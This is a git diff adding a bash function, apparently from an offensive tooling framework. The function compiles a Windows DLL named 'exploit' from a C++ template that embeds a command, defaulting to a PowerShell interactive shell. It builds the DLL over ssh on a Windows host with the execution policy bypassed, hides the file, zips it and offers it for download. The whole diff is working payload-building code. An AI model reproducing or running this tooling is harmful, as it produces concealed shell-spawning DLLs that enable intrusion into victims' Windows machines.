@@ -295,3 +295,71 @@ build_windows_msbuild() {
     fi
     touch "$msbuild_project_name.done"
 }
+
+create_windows_dll_in_windows() {
+    local command=""
+    if [[ -z $zip_program_path ]]; then
+        zip_program_path="C:\\Program Files\\7-Zip\\7z.exe"
+    fi
+    if [[ -z "$cpp_project_dir" ]]; then
+        cpp_project_dir="cpp_project"
+    fi
+    if [[ ! -d "$cpp_project_dir" ]]; then
+        mkdir "$cpp_project_dir"
+    fi
+    if [[ ! -z "$cmd" ]] && [[ -z "$command" ]]; then
+        command="$cmd"
+    fi
+    if [[ -z "$command" ]]; then
+        command=$(get_powershell_interactive_shell)
+    fi
+    if [ -z "$windows_target_filename" ]; then
+        windows_target_filename="exploit"
+    fi
+    if [[ -z "$project_zip_file" ]]; then
+        project_zip_file="$cpp_project_dir.zip"
+    fi
+    if [[ -z "$cpp_file_location" ]]; then
+        cpp_file_location="$SCRIPTDIR/../c/run_windows_dll.cpp"
+    fi
+    local cpp_project_file_location="$cpp_project_dir/$windows_target_filename.cpp"
+    cp "$cpp_file_location" "$cpp_project_file_location"
+    if [[ -z $cpp_project_output_dir ]]; then
+        cpp_project_output_dir="$cpp_project_dir/output"
+    fi
+    if [[ -d "$cpp_project_output_dir" ]]; then
+        rm -rf "$cpp_project_output_dir"
+    fi
+    if [[ ! -d "$cpp_project_output_dir" ]]; then
+        mkdir -p "$cpp_project_output_dir"
+    fi
+    string_length=${#command}
+    echo "The length of the cmd string is: $string_length" >> $trail_log
+    command=$(echo $command | sed -E 's/"/\\"/g')
+    command=$(escape_sed "$command")
+    sed -E -i "s/\{command\}/$command/g" "$cpp_project_file_location"
+    cp "$SCRIPTDIR/../ps1/compile_visualstudio_cpp.ps1" .
+    sed -E -i "s/\{cpp_source\}/$windows_target_filename.cpp/g" compile_visualstudio_cpp.ps1
+    if [[ ! -z "$cpp_args" ]]; then
+        sed -E -i "s/\{cpp_args\}/$cpp_args/g" compile_visualstudio_cpp.ps1
+    else
+        sed -E -i "s/\{cpp_args\}/\/LD/g" compile_visualstudio_cpp.ps1
+    fi
+    cp compile_visualstudio_cpp.ps1 "$cpp_project_dir/"
+    if [[ -f "$project_zip_file" ]]; then
+        rm "$project_zip_file"
+    fi
+    zip -r "$project_zip_file" "$cpp_project_dir"
+    scp "$project_zip_file" "$windows_username@$windows_computername:~/$project_zip_file" 
+    local clean_command="del /S /Q /F $cpp_project_dir && rmdir /S /Q $cpp_project_dir"
+    local build_command="tar -xf $project_zip_file && cd $cpp_project_dir && powershell -ExecutionPolicy Bypass -File compile_visualstudio_cpp.ps1"
+    local hide_command="attrib +h $cpp_project_dir/$windows_target_filename.dll"
+    local zip_command="del $project_zip_file && cd /D $cpp_project_dir && \"$zip_program_path\" a -tzip ..\\$project_zip_file $windows_target_filename.dll"
+    ssh $windows_username@$windows_computername "$clean_command"
+    ssh $windows_username@$windows_computername "$build_command"
+    ssh $windows_username@$windows_computername "$hide_command"
+    ssh $windows_username@$windows_computername "$zip_command"
+    scp "$windows_username@$windows_computername:~/$project_zip_file" $cpp_project_output_dir
+    generate_windows_download "$cpp_project_output_dir/$project_zip_file" "$project_zip_file"
+    echo "tar -xf $project_zip_file"
+}
